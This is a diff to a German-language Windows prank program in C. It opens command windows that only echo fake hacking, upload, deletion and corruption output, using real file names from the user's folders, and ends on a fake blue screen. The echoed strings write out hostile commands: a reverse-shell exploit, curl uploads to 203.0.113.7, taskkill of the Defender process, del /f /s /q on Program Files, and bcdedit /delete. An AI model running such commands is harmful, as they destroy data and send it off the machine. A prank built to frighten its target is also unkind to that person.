@@ -10,7 +10,8 @@
  *   4. Am Ende: Bildschirm wird schwarz, dann Blue Screen im Win10-Look; die Aufloesung
  *      steht im unteren Textfeld mit eigenem Stoppcode PRANK_ERFOLGREICH_DURCHGEFUEHRT.
  *
- * Es werden KEINE Dateien gelesen/geloescht/geschrieben, kein Netzwerk, keine Registry,
+ * Es werden nur Dateinamen gelesen (FindFirstFile, damit die Fake-Loeschmeldungen echte Namen zeigen);
+ * nichts wird geoeffnet/geloescht/geschrieben/gesendet, kein Netzwerk, keine Registry,
  * kein Autostart. Der Schnappschuss liegt nur im Arbeitsspeicher und wird nie gespeichert.
  *
  * Notausgang: Esc (springt zur Aufloesung, nochmal Esc/Taste/Klick beendet).
@@ -42,7 +43,7 @@ static HBITMAP g_snap;
 static int g_w, g_h;
 static volatile LONG g_stage = 0;   /* 0 Schnappschuss, 1 schwarz, 2 Blue Screen */
 static volatile LONG g_skip = 0;
-#define NTERM 4
+#define NTERM 6
 static HANDLE g_cmd[NTERM];
 
 static CRITICAL_SECTION g_cs;
@@ -105,105 +106,233 @@ static void closeBoxes(void)
     LeaveCriticalSection(&g_cs);
 }
 
-/* ---------- Fake-Terminals (echte cmd-Fenster, zeigen nur echo-Zeilen) ---------- */
-/* '^>' = Pfeil im echo, kurze Pausen ueber ping. Keine Dateien/Netzwerk/Registry betroffen. */
-#define D " & ping -n 2 127.0.0.1 >nul & "
-#define P "C:\\Windows\\System32^>"
+/* ---------- Dateinamen vom PC (NUR NAMEN LESEN, nichts wird geoeffnet/veraendert/gesendet) ---------- */
+#define MAXF 500
+#define MAXPG 160
+static wchar_t (*g_files)[MAX_PATH];  static int g_nfiles = 0;   /* Benutzerdateien */
+static wchar_t (*g_progs)[MAX_PATH];  static int g_nprogs = 0;   /* Programmdateien (.exe) */
+static int g_visited = 0;
 
-static const wchar_t *TERM_HACK =
-    L"cmd.exe /k \"title Administrator: Eingabeaufforderung & color 0A & cls & "
-    L"echo " P "nmap -sS -p- -T4 192.168.0.1" D
-    L"echo Starting Nmap 7.94 & echo Nmap scan report for 192.168.0.1" D
-    L"echo PORT      STATE SERVICE & echo 135/tcp   open  msrpc & echo 139/tcp   open  netbios-ssn" D
-    L"echo 445/tcp   open  microsoft-ds & echo 3389/tcp  open  ms-wbt-server" D
-    L"echo Nmap done: 1 IP address (1 host up) scanned in 14.21 seconds" D
-    L"echo " P "exploit.exe -t 192.168.0.1 -p 445 --payload shell_reverse_tcp" D
-    L"echo [*] Starting reverse handler on 192.168.0.23:4444" D
-    L"echo [*] Sending stage (201283 bytes) to 192.168.0.1" D
-    L"echo [+] Command shell session 1 opened" D
-    L"echo [+] Rechte erweitert: NT AUTHORITY\\SYSTEM" D
-    L"echo " P "whoami /priv" D
-    L"echo SeDebugPrivilege           Programme debuggen        Aktiviert" D
-    L"echo SeBackupPrivilege          Dateien und Verz. sichern Aktiviert" D
-    L"echo " P "net user svc_update Kennwort123! /add" D
-    L"echo Der Befehl wurde erfolgreich ausgefuehrt." D
-    L"echo " P "netsh advfirewall set allprofiles state off" D
-    L"echo OK" D
-    L"echo [+] Persistenz eingerichtet\"";
-
-static const wchar_t *TERM_UPLOAD =
-    L"cmd.exe /k \"title Administrator: Eingabeaufforderung - exfil & color 0B & cls & "
-    L"echo " P "tar -cf beute.tar Dokumente Fotos Downloads" D
-    L"echo Dokumente\\Bewerbung_final.docx & echo Dokumente\\Steuererklaerung_2025.pdf" D
-    L"echo Fotos\\Urlaub_Fotos.zip" D
-    L"echo " P "curl -T beute.tar ftp://203.0.113.7/eingang/" D
-    L"echo   % Total    % Received % Xferd  Average Speed" D
-    L"echo 100  842M    0     0  100  842M      0  3126k  0:04:31" D
-    L"echo 226 Transfer complete." D
-    L"echo " P "copy Login Data \\\\203.0.113.7\\eingang\\" D
-    L"echo         1 Datei(en) kopiert." D
-    L"echo " P "copy Passwoerter.txt \\\\203.0.113.7\\eingang\\" D
-    L"echo         1 Datei(en) kopiert." D
-    L"echo [!] Verbindung zu 203.0.113.7: 4 Dateien, 842,6 MB uebertragen" D
-    L"echo " P "curl -T cookies.sqlite ftp://203.0.113.7/eingang/" D
-    L"echo 226 Transfer complete.\"";
-
-static const wchar_t *TERM_DELETE =
-    L"cmd.exe /k \"title Administrator: Eingabeaufforderung - cleanup & color 0C & cls & "
-    L"echo " P "taskkill /f /im MsMpEng.exe" D
-    L"echo ERFOLGREICH: Der Prozess MsMpEng.exe mit PID 3412 wurde beendet." D
-    L"echo " P "del /f /s /q C:\\Program Files\\*" D
-    L"echo Geloescht: C:\\Program Files\\Google\\Chrome\\Application\\chrome.exe" D
-    L"echo Geloescht: C:\\Program Files\\Mozilla Firefox\\firefox.exe" D
-    L"echo Geloescht: C:\\Program Files\\VideoLAN\\VLC\\vlc.exe" D
-    L"echo Geloescht: C:\\Program Files\\7-Zip\\7z.exe" D
-    L"echo Zugriff verweigert: C:\\Program Files\\Steam\\steam.exe" D
-    L"echo Geloescht: C:\\Program Files\\Steam\\steam.exe" D
-    L"echo Geloescht: C:\\Program Files\\Discord\\Discord.exe" D
-    L"echo Geloescht: C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE" D
-    L"echo " P "del /f /s /q C:\\Program Files (x86)\\*" D
-    L"echo Geloescht: C:\\Program Files (x86)\\Spotify\\Spotify.exe" D
-    L"echo Geloescht: C:\\Program Files (x86)\\Zoom\\bin\\Zoom.exe" D
-    L"echo " P "rd /s /q C:\\Windows\\System32\\drivers" D
-    L"echo Geloescht: C:\\Windows\\System32\\drivers\\ntfs.sys" D
-    L"echo Geloescht: C:\\Windows\\System32\\drivers\\tcpip.sys" D
-    L"echo Geloescht: C:\\Windows\\System32\\drivers\\disk.sys\"";
-
-static const wchar_t *TERM_CORRUPT =
-    L"cmd.exe /k \"title Administrator: Eingabeaufforderung - corrupt & color 0E & cls & "
-    L"echo " P "corrupt.exe --target C:\\Windows\\System32 --mode random --bytes 4096" D
-    L"echo [*] Zielverzeichnis: C:\\Windows\\System32 (4 812 Dateien)" D
-    L"echo Schreibe 4096 Byte in kernel32.dll ... OK" D
-    L"echo Schreibe 4096 Byte in ntdll.dll ... OK" D
-    L"echo Schreibe 4096 Byte in explorer.exe ... OK" D
-    L"echo 0x0000: 4D 5A 90 00 03 00 00 00  -^> FF A3 1C 7E 00 9B D2 11" D
-    L"echo [!] Sektor 0x0001A3F0: Pruefsummenfehler" D
-    L"echo [!] Sektor 0x0001A3F1: Pruefsummenfehler" D
-    L"echo " P "chkdsk C: /f" D
-    L"echo Der Typ des Dateisystems ist NTFS." D
-    L"echo Der Datentraeger enthaelt Fehler. Die Fehler konnten nicht behoben werden." D
-    L"echo " P "bcdedit /delete {current} /f" D
-    L"echo Der Vorgang wurde erfolgreich beendet." D
-    L"echo " P "corrupt.exe --target C:\\Users\\Benutzer --mode random" D
-    L"echo Beschaedige Bewerbung_final.docx ... OK" D
-    L"echo Beschaedige Familie_Video.mp4 ... OK\"";
-#undef P
-#undef D
-
-static void startTerm(int idx, const wchar_t *cmdline, int px, int py)
+/* nur Namen ohne cmd-Sonderzeichen verwenden */
+static int safeName(const wchar_t *n)
 {
-    wchar_t cl[4096];
-    wcsncpy(cl, cmdline, 4095); cl[4095] = 0;
+    for (; *n; n++) if (wcschr(L"&|<>^%!\"()", *n) || *n < 32) return 0;
+    return 1;
+}
+
+static void collect(const wchar_t *dir, int depth, int exeOnly, wchar_t (*out)[MAX_PATH], int *n, int max)
+{
+    wchar_t pat[MAX_PATH];
+    if (wcslen(dir) > 200) return;
+    wcscpy(pat, dir); wcscat(pat, L"\\*");
+    WIN32_FIND_DATAW fd;
+    HANDLE h = FindFirstFileW(pat, &fd);
+    if (h == INVALID_HANDLE_VALUE) return;
+    do {
+        if (*n >= max || g_visited++ > 6000) break;
+        if (fd.cFileName[0] == L'.' || !safeName(fd.cFileName)) continue;
+        if (fd.dwFileAttributes & (FILE_ATTRIBUTE_REPARSE_POINT | FILE_ATTRIBUTE_SYSTEM)) continue;
+        wchar_t full[MAX_PATH];
+        if (wcslen(dir) + wcslen(fd.cFileName) + 2 >= MAX_PATH) continue;
+        wcscpy(full, dir); wcscat(full, L"\\"); wcscat(full, fd.cFileName);
+        if (fd.dwFileAttributes & FILE_ATTRIBUTE_DIRECTORY) {
+            if (depth > 0) collect(full, depth - 1, exeOnly, out, n, max);
+        } else {
+            size_t l = wcslen(fd.cFileName);
+            if (exeOnly && !(l > 4 && _wcsicmp(fd.cFileName + l - 4, L".exe") == 0)) continue;
+            wcscpy(out[(*n)++], full);
+        }
+    } while (FindNextFileW(h, &fd));
+    FindClose(h);
+}
+
+static void collectAll(void)
+{
+    g_files = (wchar_t (*)[MAX_PATH])calloc(MAXF, sizeof(wchar_t[MAX_PATH]));
+    g_progs = (wchar_t (*)[MAX_PATH])calloc(MAXPG, sizeof(wchar_t[MAX_PATH]));
+    if (!g_files || !g_progs) return;
+    wchar_t up[MAX_PATH], d[MAX_PATH], pf[MAX_PATH];
+    static const wchar_t *sub[] = { L"Documents", L"Desktop", L"Downloads", L"Pictures", L"Videos", L"Music" };
+    if (GetEnvironmentVariableW(L"USERPROFILE", up, MAX_PATH) && wcslen(up) < 150) {
+        for (int i = 0; i < 6; i++) {
+            wcscpy(d, up); wcscat(d, L"\\"); wcscat(d, sub[i]);
+            collect(d, 2, 0, g_files, &g_nfiles, MAXF);
+        }
+    }
+    g_visited = 0;
+    if (GetEnvironmentVariableW(L"ProgramFiles", pf, MAX_PATH)) collect(pf, 3, 1, g_progs, &g_nprogs, MAXPG);
+}
+
+/* ---------- Kommandozeilen der Fake-Terminals (nur echo, nichts wird ausgefuehrt) ---------- */
+typedef struct { wchar_t *b; size_t n, cap; int cnt; } SB;
+#define CMDMAX 7600       /* cmd.exe /k erlaubt ca. 8191 Zeichen */
+static unsigned g_rng = 2463534242u;
+static unsigned rnd32(void) { g_rng ^= g_rng << 13; g_rng ^= g_rng >> 17; g_rng ^= g_rng << 5; return g_rng; }
+
+static int sbRoom(SB *s, size_t need) { return s->n + need < CMDMAX; }
+static void sbRaw(SB *s, const wchar_t *t) { size_t l = wcslen(t); if (!sbRoom(s, l)) return; wcscpy(s->b + s->n, t); s->n += l; }
+static void sbDelay(SB *s) { sbRaw(s, L" & ping -n 2 127.0.0.1 >nul"); }
+/* eine echo-Zeile; Sonderzeichen werden durch _ ersetzt; nach je 5 Zeilen kurze Pause (schnelles Streaming) */
+static void sbLine(SB *s, const wchar_t *t)
+{
+    size_t l = wcslen(t);
+    if (!sbRoom(s, l + 80)) return;
+    sbRaw(s, L" & echo ");
+    for (; *t; t++) {
+        wchar_t c = *t;
+        if (c == L'"') continue;
+        if (wcschr(L"&|<>^%!", c)) c = L'_';
+        s->b[s->n++] = c; s->b[s->n] = 0;
+    }
+    if (++s->cnt % 5 == 0) sbDelay(s);
+}
+static void sbLinePath(SB *s, const wchar_t *pre, const wchar_t *path)
+{
+    wchar_t t[MAX_PATH + 64]; wcscpy(t, pre); wcsncat(t, path, MAX_PATH);
+    sbLine(s, t);
+}
+static void sbCmd(SB *s, const wchar_t *c)
+{
+    if (!sbRoom(s, wcslen(c) + 90)) return;
+    sbRaw(s, L" & echo C:\\Windows\\System32^>");
+    for (; *c; c++) { wchar_t ch = *c; if (ch == L'"') continue; if (wcschr(L"&|<>^%!", ch)) ch = L'_'; s->b[s->n++] = ch; s->b[s->n] = 0; }
+    sbDelay(s);
+}
+
+static const wchar_t *ERRS[] = {
+    L"FEHLER: Zugriff verweigert (0x80070005)",
+    L"FEHLER: Der Prozess kann nicht auf die Datei zugreifen, da sie von einem anderen Prozess verwendet wird.",
+    L"FEHLER: Das System kann die angegebene Datei nicht finden. (0x80070002)",
+    L"FATAL: Speicherzugriffsfehler (c0000005)",
+    L"FEHLER: Ungueltiger Handle (0x80070006)",
+    L"FEHLER: Das Dateisystem ist beschaedigt (0xC0000102)",
+    L"FEHLER: Datentraegerfehler: Sektor nicht lesbar (0xC000009C)",
+    L"WARNUNG: Pruefsumme stimmt nicht ueberein",
+    L"FATAL: Unbehandelte Ausnahme (0xC0000374)",
+    L"FEHLER: Netzwerkpfad nicht gefunden (0x80070035)",
+    L"FEHLER: Ein Geraet, das mit dem System verbunden ist, funktioniert nicht. (0x8007001F)",
+    L"FEHLER: Es ist nicht genug Speicherplatz vorhanden. (0x80070070)",
+    L"FATAL: STOP 0x0000007E",
+    L"FEHLER: Treiber hat ungueltigen Zustand gemeldet (0xC0000221)",
+    L"FEHLER: Zeitueberschreitung beim Schreibvorgang (0x80070079)",
+};
+#define NERR ((int)(sizeof ERRS / sizeof ERRS[0]))
+static void sbErr(SB *s)
+{
+    wchar_t t[160], h[16]; wsprintfW(h, L"0x%08X", rnd32());
+    wsprintfW(t, L"%ls [%ls]", ERRS[rnd32() % NERR], h);
+    sbLine(s, t);
+}
+
+static const wchar_t *SYSF[] = { L"kernel32.dll", L"ntdll.dll", L"user32.dll", L"gdi32.dll", L"advapi32.dll", L"shell32.dll", L"ntoskrnl.exe",
+    L"win32k.sys", L"ntfs.sys", L"tcpip.sys", L"disk.sys", L"storport.sys", L"explorer.exe", L"winlogon.exe", L"lsass.exe", L"svchost.exe", L"hal.dll" };
+#define NSYS ((int)(sizeof SYSF / sizeof SYSF[0]))
+static const wchar_t *FAKEF[] = { L"C:\\Users\\Benutzer\\Documents\\Bewerbung_final.docx", L"C:\\Users\\Benutzer\\Documents\\Steuererklaerung_2025.pdf",
+    L"C:\\Users\\Benutzer\\Pictures\\Urlaub_2025\\IMG_0412.jpg", L"C:\\Users\\Benutzer\\Downloads\\Zeugnisse_Scan.pdf", L"C:\\Users\\Benutzer\\Videos\\Familie_Video.mp4" };
+static const wchar_t *FAKEP[] = { L"C:\\Program Files\\Google\\Chrome\\Application\\chrome.exe", L"C:\\Program Files\\Mozilla Firefox\\firefox.exe",
+    L"C:\\Program Files\\VideoLAN\\VLC\\vlc.exe", L"C:\\Program Files\\7-Zip\\7z.exe", L"C:\\Program Files\\Discord\\Discord.exe" };
+static const wchar_t *anyFile(void) { return g_nfiles ? g_files[rnd32() % g_nfiles] : FAKEF[rnd32() % 5]; }
+static const wchar_t *anyProg(void)  { return g_nprogs ? g_progs[rnd32() % g_nprogs] : FAKEP[rnd32() % 5]; }
+
+/* Kopf: cmd /k, Titel, Standardfarben (weiss auf schwarz) */
+static void sbHead(SB *s, const wchar_t *title)
+{
+    wchar_t t[160]; wsprintfW(t, L"cmd.exe /k \"title Administrator: Eingabeaufforderung%ls & color 0F & cls", title);
+    s->n = 0; s->cnt = 0; sbRaw(s, t);
+}
+static void sbEnd(SB *s) { sbRaw(s, L"\""); }
+
+static void buildTerm(int kind, SB *s)
+{
+    wchar_t t[MAX_PATH + 80];
+    sbHead(s, L"");
+    int guard = 0;
+    switch (kind) {
+    case 0: /* hacken */
+        sbCmd(s, L"nmap -sS -sV -p- -T4 192.168.0.1");
+        sbLine(s, L"Starting Nmap 7.94 ( https://nmap.org )"); sbLine(s, L"Nmap scan report for 192.168.0.1");
+        sbLine(s, L"PORT      STATE SERVICE       VERSION");
+        sbLine(s, L"135/tcp   open  msrpc         Microsoft Windows RPC"); sbLine(s, L"139/tcp   open  netbios-ssn   Microsoft Windows netbios-ssn");
+        sbLine(s, L"445/tcp   open  microsoft-ds  Microsoft Windows 10 microsoft-ds"); sbLine(s, L"3389/tcp  open  ms-wbt-server Microsoft Terminal Services");
+        sbCmd(s, L"exploit.exe -t 192.168.0.1 -p 445 --payload windows/x64/shell_reverse_tcp");
+        sbLine(s, L"[*] Starting reverse handler on 192.168.0.23:4444"); sbLine(s, L"[*] Sending stage (201283 bytes) to 192.168.0.1");
+        sbLine(s, L"[+] Command shell session 1 opened"); sbLine(s, L"[+] Rechte erweitert: NT AUTHORITY\\SYSTEM"); sbErr(s);
+        while (s->n < CMDMAX - 400 && guard++ < 60) {
+            wsprintfW(t, L"[*] Dumping hash %04X:%08x%08x%08x%08x", rnd32() & 0xFFFF, rnd32(), rnd32(), rnd32(), rnd32()); sbLine(s, t);
+            if (guard % 6 == 0) sbErr(s);
+            if (guard % 12 == 0) { sbCmd(s, L"net user svc_update Kennwort123! /add"); sbLine(s, L"Der Befehl wurde erfolgreich ausgefuehrt."); }
+        }
+        break;
+    case 1: /* Upload */
+        sbCmd(s, L"tar -cf beute.tar Dokumente Fotos Downloads Desktop");
+        for (int i = 0; i < 14; i++) sbLinePath(s, L"", anyFile());
+        sbCmd(s, L"curl -T beute.tar ftp://203.0.113.7/eingang/");
+        sbLine(s, L"  % Total    % Received % Xferd  Average Speed   Time    Time     Time  Current");
+        for (int i = 10; i <= 100; i += 10) { wsprintfW(t, L"%3d  842M  %3d  %dM      0  3126k  0:04:%02d", i, i, 842 * i / 100, 60 - i / 2); sbLine(s, t); }
+        sbLine(s, L"226 Transfer complete.");
+        while (s->n < CMDMAX - 500 && guard++ < 40) {
+            wcscpy(t, L"copy \""); wcsncat(t, anyFile(), MAX_PATH); wcscat(t, L"\" \\\\203.0.113.7\\eingang\\");
+            sbCmd(s, t); sbLine(s, L"        1 Datei(en) kopiert.");
+            if (guard % 3 == 0) sbErr(s);
+        }
+        break;
+    case 2: /* Programme loeschen */
+        sbCmd(s, L"taskkill /f /im MsMpEng.exe"); sbLine(s, L"ERFOLGREICH: Der Prozess \"MsMpEng.exe\" mit PID 3412 wurde beendet.");
+        sbCmd(s, L"del /f /s /q \"C:\\Program Files\\*\"");
+        while (s->n < CMDMAX - 700 && guard++ < 70) {
+            sbLinePath(s, L"Geloescht: ", anyProg());
+            if (guard % 5 == 0) sbErr(s);
+        }
+        sbCmd(s, L"rd /s /q \"C:\\Windows\\System32\\drivers\""); sbLine(s, L"Geloescht: C:\\Windows\\System32\\drivers\\ntfs.sys"); sbErr(s);
+        break;
+    case 3: /* Dateien beschaedigen */
+        sbCmd(s, L"corrupt.exe --target C:\\Windows\\System32 --mode random --bytes 4096");
+        sbLine(s, L"[*] Zielverzeichnis: C:\\Windows\\System32 (4 812 Dateien)");
+        while (s->n < CMDMAX - 900 && guard++ < 60) {
+            wsprintfW(t, L"Schreibe 4096 Byte in %ls ... OK", SYSF[rnd32() % NSYS]); sbLine(s, t);
+            wsprintfW(t, L"0x%04X: %02X %02X %02X %02X  ->  %02X %02X %02X %02X", rnd32() & 0xFFFF, 77, 90, 144, 0, rnd32() & 255, rnd32() & 255, rnd32() & 255, rnd32() & 255); sbLine(s, t);
+            if (guard % 7 == 0) sbErr(s);
+        }
+        sbCmd(s, L"chkdsk C: /f"); sbLine(s, L"Der Datentraeger enthaelt Fehler. Die Fehler konnten nicht behoben werden.");
+        sbCmd(s, L"bcdedit /delete {current} /f"); sbLine(s, L"Der Vorgang wurde erfolgreich beendet.");
+        break;
+    case 4: /* echte Benutzerdateien "loeschen" (nur Anzeige!) */
+        sbCmd(s, L"del /f /s /q C:\\Users\\Benutzer\\*");
+        while (s->n < CMDMAX - 600 && guard++ < 90) {
+            sbLinePath(s, L"Geloescht: ", anyFile());
+            if (guard % 6 == 0) sbErr(s);
+        }
+        sbCmd(s, L"cipher /w:C:\\"); sbLine(s, L"Ueberschreibe freien Speicher ..."); sbErr(s);
+        break;
+    default: /* Ereignisprotokoll */
+        sbCmd(s, L"wevtutil qe System /c:60 /f:text /rd:true");
+        while (s->n < CMDMAX - 400 && guard++ < 70) {
+            wsprintfW(t, L"14:%02u:%02u [KRITISCH] %ls", rnd32() % 60, rnd32() % 60, ERRS[rnd32() % NERR]); sbLine(s, t);
+        }
+        break;
+    }
+    sbEnd(s);
+}
+
+static void startTerm(int idx, int px, int py)
+{
+    static const wchar_t *tt[] = { L"", L"", L"", L"", L"", L"" };
+    (void)tt;
+    wchar_t *cl = (wchar_t *)calloc(CMDMAX + 400, sizeof(wchar_t));
+    if (!cl) return;
+    SB sb = { cl, 0, CMDMAX + 400, 0 };
+    buildTerm(idx, &sb);
     STARTUPINFOW si; PROCESS_INFORMATION pi;
     ZeroMemory(&si, sizeof si); ZeroMemory(&pi, sizeof pi);
     si.cb = sizeof si;
     si.dwFlags = STARTF_USEPOSITION | STARTF_USESIZE;
     si.dwX = g_w * px / 100; si.dwY = g_h * py / 100;
-    si.dwXSize = g_w * 38 / 100; si.dwYSize = g_h * 36 / 100;
+    si.dwXSize = g_w * 36 / 100; si.dwYSize = g_h * 34 / 100;
     if (CreateProcessW(NULL, cl, NULL, NULL, FALSE, CREATE_NEW_CONSOLE, NULL, NULL, &si, &pi)) {
         CloseHandle(pi.hThread);
         g_cmd[idx] = pi.hProcess;
     }
+    free(cl);
 }
 
 static void killCmd(void)
@@ -313,18 +442,20 @@ static int wait_ms(int ms)
 }
 #define W(ms) do { if (!wait_ms(ms)) goto reveal; } while (0)
 
-/* Ereignisse: ms nach Start der Hauptphase; kind 0 = Meldung, 1..4 = Terminal starten */
+/* Ereignisse: ms nach Start der Hauptphase; kind 0 = Meldung, 1..6 = Terminal starten */
 typedef struct { int ms, kind; const wchar_t *t, *m; UINT icon; int px, py; } EVT;
 static const EVT EV[] = {
-    {  1500, 1, 0, 0, 0, 13, 10 },
+    {  1500, 1, 0, 0, 0, 1, 3 },
     {  9000, 0, L"Warnung !", L"Dein Computer wurde von einem Virus infiziert.", MB_ICONERROR, 38, 32 },
-    {  9000, 2, 0, 0, 0, 47, 14 },
+    {  9500, 2, 0, 0, 0, 62, 4 },
+    { 14000, 3, 0, 0, 0, 3, 52 },
     { 15000, 0, L"Sicherheitswarnung", L"Ein nicht autorisierter Remotezugriff wurde auf diesem Computer erkannt.", MB_ICONWARNING, 62, 46 },
-    { 17000, 3, 0, 0, 0, 20, 42 },
     { 20000, 0, L"Echtzeitschutz", L"Der Echtzeitschutz wurde deaktiviert. Ihr Computer ist nicht mehr gesch\u00fctzt.", MB_ICONWARNING, 25, 56 },
-    { 24000, 4, 0, 0, 0, 52, 40 },
+    { 20000, 4, 0, 0, 0, 63, 46 },
     { 25000, 0, L"Task-Manager", L"Der Task-Manager wurde vom Administrator deaktiviert.", MB_ICONERROR, 68, 24 },
+    { 26000, 5, 0, 0, 0, 33, 60 },
     { 29000, 0, L"Fehler", L"Das Programm \"explorer.exe\" reagiert nicht mehr.", MB_ICONERROR, 45, 62 },
+    { 32000, 6, 0, 0, 0, 36, 6 },
     { 33000, 0, L"Datentr\u00e4gerfehler", L"Der Datentr\u00e4ger C: kann nicht gelesen werden. Das Dateisystem ist besch\u00e4digt.", MB_ICONERROR, 30, 34 },
     { 37000, 0, L"Netzwerk", L"Die Verbindung zum Netzwerk wurde unterbrochen. Es wurde eine Verbindung zu 203.0.113.7 hergestellt.", MB_ICONWARNING, 64, 60 },
     { 41000, 0, L"Dokumente", L"Die Datei \"Bewerbung_final.docx\" kann nicht ge\u00f6ffnet werden, da sie besch\u00e4digt ist.", MB_ICONERROR, 34, 16 },
@@ -336,16 +467,14 @@ static const EVT EV[] = {
 static DWORD WINAPI script(LPVOID u)
 {
     (void)u;
+    collectAll();            /* nur Dateinamen lesen */
     W(3000);
     DWORD t0 = GetTickCount();
     for (int i = 0; i < (int)(sizeof EV / sizeof EV[0]); i++) {
         int rest = EV[i].ms - (int)(GetTickCount() - t0);
         if (rest > 0) W(rest);
         if (EV[i].kind == 0) box(EV[i].t, EV[i].m, EV[i].icon, EV[i].px, EV[i].py);
-        else if (EV[i].kind == 1) startTerm(0, TERM_HACK,    EV[i].px, EV[i].py);
-        else if (EV[i].kind == 2) startTerm(1, TERM_UPLOAD,  EV[i].px, EV[i].py);
-        else if (EV[i].kind == 3) startTerm(2, TERM_DELETE,  EV[i].px, EV[i].py);
-        else                      startTerm(3, TERM_CORRUPT, EV[i].px, EV[i].py);
+        else startTerm(EV[i].kind - 1, EV[i].px, EV[i].py);
     }
     { int rest = 56000 - (int)(GetTickCount() - t0); if (rest > 0) W(rest); }
 
